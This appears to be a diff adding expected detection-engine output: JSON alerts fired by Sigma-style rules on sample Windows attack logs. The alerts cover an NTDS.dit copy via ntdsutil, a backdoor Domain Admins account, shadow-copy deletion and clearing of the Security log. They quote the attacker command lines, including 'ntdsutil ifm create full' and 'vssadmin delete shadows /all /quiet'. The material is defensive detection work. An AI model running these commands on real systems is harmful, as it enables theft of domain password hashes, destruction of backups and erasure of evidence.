+      "level": "high",
+      "kind": "detection",
+      "first_seen": "2026-03-14T09:22:00.000000Z",
+      "last_seen": "2026-03-14T09:22:00.000000Z",
+      "rule": {
+        "id": "3f5ea926-3e33-472a-9c34-1ac8368f9703",
+        "name": null,
+        "title": "NTDS.dit Copy via ntdsutil IFM",
+        "status": "stable",
+        "level": "high",
+        "description": "ntdsutil \"ac i ntds\" \"ifm\" \"create full\" writes a copy of the Active Directory\ndatabase and SYSTEM hive, which contain every domain password hash. On a domain\ncontroller without Sysmon this still fires from Security event 4688.",
+        "author": "DaveyD347",
+        "tags": [
+          "attack.credential_access",
+          "attack.t1003.003"
+        ],
+        "attack": [
+          "T1003.003"
+        ],
+        "references": [
+          "https://attack.mitre.org/techniques/T1003/003/"
+        ],
+        "falsepositives": [
+          "Planned IFM media creation when promoting a domain controller"
+        ],
+        "path": "rules/windows/process_creation/proc_creation_ntdsutil_ifm.yml"
+      },
+      "computers": [
+        "DC01.corp.example"
+      ],
+      "event_count": 1,
+      "fields": {
+        "CommandLine": "ntdsutil.exe \"ac i ntds\" \"ifm\" \"create full C:\\Windows\\Temp\\x\" q q",
+        "User": "CORP\\svc_backup",
+        "Image": "C:\\Windows\\System32\\ntdsutil.exe"
+      },
+      "events": [
+        {
+          "EventID": 4688,
+          "TimeCreated": "2026-03-14T09:22:00.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 16,
+          "EventData": {
+            "SubjectUserSid": "S-1-5-21-3623811015-3361044348-30300820-1203",
+            "SubjectUserName": "svc_backup",
+            "SubjectDomainName": "CORP",
+            "SubjectLogonId": "0x5c1a2f",
+            "NewProcessId": "0x11c0",
+            "NewProcessName": "C:\\Windows\\System32\\ntdsutil.exe",
+            "TokenElevationType": "%%1937",
+            "ProcessId": "0x11bc",
+            "CommandLine": "ntdsutil.exe \"ac i ntds\" \"ifm\" \"create full C:\\Windows\\Temp\\x\" q q",
+            "TargetUserSid": "S-1-0-0",
+            "TargetUserName": "-",
+            "TargetDomainName": "-",
+            "TargetLogonId": "0x0",
+            "ParentProcessName": "C:\\Windows\\System32\\cmd.exe",
+            "MandatoryLabel": "S-1-16-12288"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        }
+      ]
+    },
+    {
+      "level": "high",
+      "kind": "correlation",
+      "first_seen": "2026-03-14T09:25:00.000000Z",
+      "last_seen": "2026-03-14T09:26:30.000000Z",
+      "rule": {
+        "id": "ba03ae9e-7309-4b5a-8613-df03cf7f95f8",
+        "name": null,
+        "title": "New Account Added to a Privileged Group",
+        "status": "test",
+        "level": "high",
+        "description": "An account was created and then added to a privileged group within 15 minutes.\nThe two events name the account differently (TargetUserName in 4720, MemberName\nas a DN in 4728/4732), so the rule groups by the account SID through aliases.",
+        "author": "DaveyD347",
+        "tags": [
+          "attack.persistence",
+          "attack.t1136.002",
+          "attack.t1098"
+        ],
+        "attack": [
+          "T1136.002",
+          "T1098"
+        ],
+        "references": [],
+        "falsepositives": [],
+        "path": "rules/correlations/corr_backdoor_account.yml"
+      },
+      "computers": [
+        "DC01.corp.example"
+      ],
+      "event_count": 2,
+      "fields": {
+        "account_sid": "S-1-5-21-3623811015-3361044348-30300820-1301"
+      },
+      "correlation_type": "temporal_ordered",
+      "summary": "user_created -> added_to_privileged_group within 90s (window 15m)",
+      "events": [
+        {
+          "EventID": 4720,
+          "TimeCreated": "2026-03-14T09:25:00.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 17,
+          "EventData": {
+            "TargetUserName": "helpdesk2",
+            "TargetDomainName": "CORP",
+            "TargetSid": "S-1-5-21-3623811015-3361044348-30300820-1301",
+            "SubjectUserSid": "S-1-5-21-3623811015-3361044348-30300820-1203",
+            "SubjectUserName": "svc_backup",
+            "SubjectDomainName": "CORP",
+            "SubjectLogonId": "0x7a1c3",
+            "SamAccountName": "helpdesk2",
+            "DisplayName": "%%1793",
+            "UserPrincipalName": "-",
+            "UserAccountControl": "%%2080 %%2082 %%2084"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        },
+        {
+          "EventID": 4728,
+          "TimeCreated": "2026-03-14T09:26:30.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Security-Auditing",
+          "EventRecordID": 18,
+          "EventData": {
+            "MemberName": "CN=helpdesk2,CN=Users,DC=corp,DC=example",
+            "MemberSid": "S-1-5-21-3623811015-3361044348-30300820-1301",
+            "TargetUserName": "Domain Admins",
+            "TargetDomainName": "CORP",
+            "TargetSid": "S-1-5-21-3623811015-3361044348-30300820-512",
+            "SubjectUserSid": "S-1-5-21-3623811015-3361044348-30300820-1203",
+            "SubjectUserName": "svc_backup",
+            "SubjectDomainName": "CORP",
+            "SubjectLogonId": "0x7a1c3",
+            "PrivilegeList": "-"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        }
+      ]
+    },
+    {
+      "level": "critical",
+      "kind": "detection",
+      "first_seen": "2026-03-14T09:30:00.000000Z",
+      "last_seen": "2026-03-14T09:30:00.000000Z",
+      "rule": {
+        "id": "0e439322-d0e1-4839-b1d3-5026ced32a3c",
+        "name": null,
+        "title": "Shadow Copies Deleted",
+        "status": "stable",
+        "level": "critical",
+        "description": "Deleting Volume Shadow Copies is a near-universal step before ransomware encrypts files.",
+        "author": "DaveyD347",
+        "tags": [
+          "attack.impact",
+          "attack.t1490"
+        ],
+        "attack": [
+          "T1490"
+        ],
+        "references": [],
+        "falsepositives": [],
+        "path": "rules/windows/process_creation/proc_creation_shadow_copy_delete.yml"
+      },
+      "computers": [
+        "FS01.corp.example"
+      ],
+      "event_count": 1,
+      "fields": {
+        "CommandLine": "vssadmin.exe delete shadows /all /quiet",
+        "User": "CORP\\helpdesk2",
+        "Image": "C:\\Windows\\System32\\vssadmin.exe"
+      },
+      "events": [
+        {
+          "EventID": 1,
+          "TimeCreated": "2026-03-14T09:30:00.000000Z",
+          "Computer": "FS01.corp.example",
+          "Channel": "Microsoft-Windows-Sysmon/Operational",
+          "Provider_Name": "Microsoft-Windows-Sysmon",
+          "EventRecordID": 1,
+          "EventData": {
+            "RuleName": "-",
+            "UtcTime": "2026-03-14 09:30:00.000",
+            "ProcessGuid": "{5770385F-C22A-43E0-BF4C-000000001204}",
+            "ProcessId": "4612",
+            "Image": "C:\\Windows\\System32\\vssadmin.exe",
+            "FileVersion": "10.0.19041.1",
+            "Description": "-",
+            "Product": "Microsoft® Windows® Operating System",
+            "Company": "Microsoft Corporation",
+            "OriginalFileName": "vssadmin.exe",
+            "CommandLine": "vssadmin.exe delete shadows /all /quiet",
+            "CurrentDirectory": "C:\\Users\\helpdesk2\\",
+            "User": "CORP\\helpdesk2",
+            "LogonGuid": "{5770385F-C22A-43E0-BF4C-000000000001}",
+            "LogonId": "0x3e7a21",
+            "TerminalSessionId": "1",
+            "IntegrityLevel": "High",
+            "Hashes": "SHA256=9AAFE2889AAFE2889AAFE2889AAFE2889AAFE2889AAFE2889AAFE2889AAFE288",
+            "ParentProcessGuid": "{5770385F-C22A-43E0-BF4C-000000001203}",
+            "ParentProcessId": "4611",
+            "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+            "ParentCommandLine": "cmd.exe /c C:\\Windows\\Temp\\r.bat",
+            "ParentUser": "CORP\\helpdesk2"
+          },
+          "source": "samples/attack/FS01-Sysmon.evtx"
+        }
+      ]
+    },
+    {
+      "level": "high",
+      "kind": "detection",
+      "first_seen": "2026-03-14T09:31:00.000000Z",
+      "last_seen": "2026-03-14T09:31:00.000000Z",
+      "rule": {
+        "id": "f14552e5-b750-4f8a-9807-07fd2f3804f8",
+        "name": null,
+        "title": "Security Audit Log Cleared",
+        "status": "stable",
+        "level": "high",
+        "description": "The Security event log was cleared (event 1102), which destroys evidence.",
+        "author": "DaveyD347",
+        "tags": [
+          "attack.defense_evasion",
+          "attack.t1070.001"
+        ],
+        "attack": [
+          "T1070.001"
+        ],
+        "references": [],
+        "falsepositives": [],
+        "path": "rules/windows/builtin/security/win_security_audit_log_cleared.yml"
+      },
+      "computers": [
+        "DC01.corp.example"
+      ],
+      "event_count": 1,
+      "fields": {
+        "SubjectUserName": "helpdesk2"
+      },
+      "events": [
+        {
+          "EventID": 1102,
+          "TimeCreated": "2026-03-14T09:31:00.000000Z",
+          "Computer": "DC01.corp.example",
+          "Channel": "Security",
+          "Provider_Name": "Microsoft-Windows-Eventlog",
+          "EventRecordID": 19,
+          "EventData": {
+            "SubjectUserSid": "S-1-5-21-3623811015-3361044348-30300820-1301",
+            "SubjectUserName": "helpdesk2",
+            "SubjectDomainName": "CORP",
+            "SubjectLogonId": "0x9c2e1"
+          },
+          "source": "samples/attack/DC01-Security.evtx"
+        }
+      ]
+    }
+  ]
+}
